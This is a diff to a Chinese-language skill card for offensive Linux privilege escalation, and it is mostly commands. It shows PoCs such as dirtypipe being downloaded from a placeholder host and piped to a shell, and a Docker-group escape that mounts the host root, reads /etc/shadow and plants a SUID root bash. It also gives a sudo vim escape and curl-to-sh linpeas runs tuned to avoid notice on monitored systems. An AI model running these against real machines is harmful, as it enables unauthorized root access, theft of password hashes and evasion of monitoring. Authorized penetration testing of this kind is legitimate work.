@@ -136,6 +136,65 @@ ulimit -c 0                                                       # 先关 core�
 
 投放点：`<VPS>` 不通时从 `<COLLAB>` 取同一批 PoC —— `wget -qO- http://<COLLAB>/PoC/linpeas.sh | sh`、`curl -fsSL http://<COLLAB>/PoC/dirtypipe -o /tmp/.dp`；目标两个下载器都没有时用 `python3 -c "import urllib.request as u;open('/tmp/.dp','wb').write(u.urlopen('http://<COLLAB>/PoC/dirtypipe').read())"`。
 
+### 补充：offensive-linux-privesc 的可执行细节
+
+> 源卡 `hermes-skills/security/offensive-linux-privesc/SKILL.md`（19032 B）已并入本卡；以下是从该卡命令面提炼的可执行细节。
+
+**Docker Group Escape**
+
+```bash
+# Confirm group membership
+id
+groups
+
+# Mount the host root filesystem
+docker run -v /:/hostfs -it ubuntu /bin/bash
+
+# Inside the container, access host filesystem
+cat /hostfs/etc/shadow
+chroot /hostfs /bin/bash
+
+# Create a SUID bash on the host
+cp /hostfs/bin/bash /hostfs/tmp/rootbash
+chmod +s /hostfs/tmp/rootbash
+
+# Alternative: use docker socket directly
+```
+
+**Engagement Cheatsheet**
+
+```text
+PHASE 1 -- ENUMERATE
+  sudo -l                                    # First command. Always.
+  id && groups                               # Docker/lxd group?
+  find / -perm -4000 -type f 2>/dev/null     # SUID binaries
+  getcap -r / 2>/dev/null                    # Capabilities
+  cat /etc/crontab && ls -la /etc/cron.*     # Cron jobs
+  ls -la /etc/passwd /etc/shadow             # File permissions
+  cat /etc/exports 2>/dev/null               # NFS shares
+  uname -a && cat /etc/os-release            # Kernel version
+
+PHASE 2 -- QUICK WINS
+  GTFOBins lookup for SUID/sudo binaries     # https://gtfobins.github.io
+  sudo vim -c '!bash'                        # Sudo escape
+```
+
+**Automated Enumeration**
+
+```bash
+# LinPEAS -- transfer and execute
+curl -L https://github.com/peass-ng/PEASS-ng/releases/latest/download/linpeas.sh | sh | tee /dev/shm/linpeas.out
+
+# Minimal execution to reduce noise on monitored systems
+./linpeas.sh -s -q 2>/dev/null | tee /dev/shm/linpeas_quiet.out
+
+# Kernel exploit suggestion
+./linux-exploit-suggester.sh --uname "$(uname -r)"
+
+# pspy -- monitor processes without root (watches procfs)
+./pspy64 -pf -i 1000 | tee /dev/shm/pspy.out
+```
+
 ## 四、升级路径
 
 | 拿到什么 | 下一步 | 交给谁 |
